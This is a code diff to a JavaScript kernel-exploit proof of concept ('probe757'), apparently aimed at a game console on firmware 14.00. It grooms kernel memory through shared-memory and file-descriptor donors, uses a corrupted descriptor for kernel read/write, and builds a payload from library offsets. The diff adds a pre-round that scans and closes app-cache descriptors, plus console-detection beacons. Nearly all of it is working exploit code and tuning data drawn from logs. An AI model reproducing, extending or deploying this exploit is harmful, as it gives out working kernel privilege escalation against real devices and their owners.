@@ -1,9 +1,10 @@
 // probe757 RELIABILITY PROBE (now the primary 14.00 probe)
 // New primary 14.00 probe: 576x16KiB donors per donor (9 MiB each, 18 MiB total)
 // filled with single writev syscalls, both P and P2 freed in R9 before the
-// cap4096->8192 growth (splitFree=false), cross-donor active cap16k base
-// target selection, early completion right after FD cleanup, and failure
-// reason reporting. All original P756 beacons are preserved.
+// cap4096->8192 growth (splitFree=false), smart appcache fd detection/close
+// (one fstat pre-round), cross-donor active cap16k base target selection,
+// early completion right after FD cleanup, and failure reason reporting.
+// All original P756 beacons are preserved.
 // Knobs: P756_EXP.reorderR9 / freeP2First / drainBytes / maxTailTries / retryBOnTailFail.
 // Adds all-tail-candidate scan/ranking, in-run next-tail fallback on P756F hit=-1
 // (P756FB mode=nextTail), and same-run table-B retry after tail fallback misses
@@ -12,7 +13,8 @@
 // kprep creates pipe2+sockets, setsockopt options, uses kernel read/write via hitFd+36..43 to implement kernel_overlap_sockets and kernel_get_proc_file, then builds payload_args with getpid=libk+0x1ba50. Entry init should return payloadout=0 if full kernel RW/payload_init succeeds.
 // Experimental: +8 rounds of headroom for in-run tail fallback + cleanup.
 const P756_ROUNDS = 192;
-globalThis.POC_ROUNDS = P756_ROUNDS;
+// Smart-close adds a detection pre-round, so the groom needs one extra round.
+globalThis.POC_ROUNDS = P756_ROUNDS + (globalThis.CLOSE_APPCACHE !== false ? 1 : 0);
 globalThis.POC_QUIET = false;
 
 const P756_P = 0x605000000;
@@ -58,7 +60,7 @@ const P756_EXP = {
   drainMapR: 3,         // round that maps/zeros the 512 MiB source
   drainWrites: {},      // disabled: drain experiments suppressed table victim reclaim
   drainBeforeFree: true, // drain before freeing victims (keep filler pages alive)
-  splitFree: false,     // false=free both P and P2 (trunc0+trunc2) in R9 before table A growth; improves tail-reclaim odds
+  splitFree: false,     // false=free both P and P2 (trunc0+trunc2) in R9 before table A growth; host.log: 39% tail / 19% success vs 15%/3% with late splitFree
   skipNoTailGrow: true, // cap16384 cannot retire under RLIMIT_NOFILE<16384; skip dead +13 grow rounds
   maxTailTries: 3,      // max tail candidates tried per scan (including initial)
   retryBOnTailFail: false, // disabled until restore-before-grow is fixed; avoids corrupted cleanup
@@ -544,6 +546,8 @@ function poc_prepare() {
   q.pm4Rst = p756M(16 * 0x40);
   q.msg = p756M(0x200);
   q.reply = p756M(0x400);
+  // Console detector: 16 stat slots (0x80 = sizeof ino64 struct stat) fstat'd in pre-round.
+  q.statBuf = p756M(0x800);
   q.opt = p756M(0x10);
   q.ts = p756M(0x10);
   q.out1 = p756M(0x10);
@@ -720,16 +724,29 @@ function p756RecordLeaf(q, entry, level, addr, phys) {
 }
 
 function poc_run() {
-  const t = native_context.targets, R = globalThis.POC_ROUND;
+  const t = native_context.targets;
   const q = p756;
+  const SC = (globalThis.CLOSE_APPCACHE !== false);   // smart-close branch (default on)
+  const rawR = globalThis.POC_ROUND;
+  if (SC && rawR === 0) {
+    // Smart-close DETECTION pre-round: fstat the pristine baseline fds before our opens.
+    const plan = [];
+    for (let fd = 0; fd <= 15; fd++) plan.push(p756S(189, [fd, q.statBuf + fd * 0x80], 'fst' + fd));
+    plan.push(p756E());
+    q.ridx = {}; plan.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
+    return plan;
+  }
+  const R = SC ? rawR - 1 : rawR;
   if (R === 0) {
     const drainActive = Object.values(P756_EXP.drainWrites || {}).reduce((a, b) => a + b, 0) > 0;
-    const plan = [
-      p756S(5, [q.gcPath, 2], 'open_gc'),
+    const plan = [];
+    // SMART CLOSE (before our opens): only the fstat-confirmed appcache fds (q.appcacheFds,
+    // set in the detection pre-round). Native-14/fat q.doClose is false => no close.
+    if (SC && q.doClose && q.appcacheFds) for (const fd of q.appcacheFds) plan.push(p756S(6, [fd], 'closeAC' + fd));
+    plan.push(p756S(5, [q.gcPath, 2], 'open_gc'),
       p756S(482, [1, P756_SHMT | P756_SHMBIG, 0x180], 'shm'),
       p756S(482, [1, P756_SHMT, 0x180], 'xfer'),
-      p756S(482, [1, P756_SHMT | P756_SHMBIG, 0x180], 'shm2'),
-    ];
+      p756S(482, [1, P756_SHMT | P756_SHMBIG, 0x180], 'shm2'));
     if (drainActive) {
       plan.push(p756S(482, [1, P756_SHMT | P756_SHMBIG, 0x180], 'drain_shm'));
       plan.push(p756S(482, [1, P756_SHMT | P756_SHMBIG, 0x180], 'drain_shm2'));
@@ -1690,10 +1707,35 @@ function p756EmitFinal(q, err) {
 }
 
 function poc_done() {
-  const v = globalThis.POC_PREV, R = globalThis.POC_ROUND;
+  const v = globalThis.POC_PREV;
   const q = p756;
   const num = (x) => (x === null || x === undefined ? -2 : Number(BigInt.asIntN(64, x)));
   const rv = (tag) => num(v[q.ridx[tag]]);
+  const SC = (globalThis.CLOSE_APPCACHE !== false);
+  const rawR = globalThis.POC_ROUND;
+  if (SC && rawR === 0) {
+    // Detection pre-round: classify the fstat sweep, confirm the SQLite WAL appcache
+    // (a 32768B -shm among >=2 regular files) and pick the exact close set.
+    const T = { 0x8000: 'r', 0xc000: 's', 0x2000: 'c', 0x1000: 'p', 0x4000: 'd', 0x6000: 'b', 0xa000: 'l' };
+    let prof = '', reg = [], appFds = [], haveShm = false;
+    try {
+      const all = read_buffer(q.statBuf, 0x800);
+      for (let fd = 0; fd <= 15; fd++) {
+        const o = fd * 0x80, mode = all[o + 8] | (all[o + 9] << 8);
+        if (mode === 0) { prof += '.'; continue; }
+        const ifmt = mode & 0xf000; prof += (T[ifmt] || '?');
+        if (ifmt === 0x8000 && fd >= 4) {
+          let sz = 0; for (let i = 0; i < 6; i++) sz += all[o + 0x48 + i] * Math.pow(256, i);
+          reg.push(fd + ':' + sz); appFds.push(fd); if (sz === 32768) haveShm = true;
+        }
+      }
+    } catch (e) { prof = 'err'; }
+    q.doClose = (haveShm && appFds.length >= 2);
+    q.appcacheFds = q.doClose ? appFds : [];
+    p756Sync('CONSOLE_PRE', `smartClose=${q.doClose ? 1 : 0}|close=${q.appcacheFds.join(',')}|reg=${reg.join(',')}|prof=${prof}`);
+    return false;
+  }
+  const R = SC ? rawR - 1 : rawR;
   if (R === 0) {
     const drainActive = Object.values(P756_EXP.drainWrites || {}).reduce((a, b) => a + b, 0) > 0;
     q.gcFd = rv('open_gc'); q.shmFd = rv('shm'); q.xferFd = rv('xfer'); q.shm2Fd = rv('shm2');
@@ -1734,6 +1776,13 @@ function poc_done() {
     try { const c = p756Scan(P756_DST, P756_PAGES); patN = c.pat; ctl = (c.pat === basePatQwords) ? 1 : 0; } catch (e) {}
     const err = p756ReadErrno(v, q);
     p756Sync('P756B', `mmP=0x${(mmP >>> 0).toString(16)}|mmD=0x${(mmD >>> 0).toString(16)}|mmC=0x${(mmC >>> 0).toString(16)}|mmS=0x${(mmS >>> 0).toString(16)}|zero=${zD},${zC},${zS}|ml=${ml}|wAll=${wAll}|wc=${wc}|rc=${rc}|sub=${sub}|slp=${sl}|pat=${patN}|ctl=${ctl}|firstDup=${q.firstDup}|err=${err}`);
+    // Smart-close path: emit final console verdict once firstDup is known.
+    if (SC && !q.consoleDetected) {
+      q.consoleDetected = true;
+      const fdp = q.firstDup;
+      const verdict = q.doClose ? 'slim-transient' : (fdp === 14 ? 'slim' : fdp === 17 ? 'fat' : 'unknown');
+      p756Sync('CONSOLE_DETECT', `verdict=${verdict}|firstDup=${fdp}|closed=${q.doClose ? 1 : 0}|gc=${q.gcFd}`);
+    }
     if (mmP !== P756_P || mmD !== P756_DST || mmC !== P756_CMD || mmS !== P756_SRC || zD !== P756_DST_LEN || zC !== P756_CMD_LEN || zS !== P756_SZ || ml !== 0 || wAll !== P756_PAGES * P756_SZ || wc !== P756_PAGES * 0x1c || rc !== P756_PAGES * 0x1c || sub !== 0 || sl !== 0 || !ctl || q.firstDup < 0) q.stop = true;
     if (!q.stop) p756BuildReadPm4(q.pm4, P756_P, P756_DST + P756_VPLEN);
     return false;
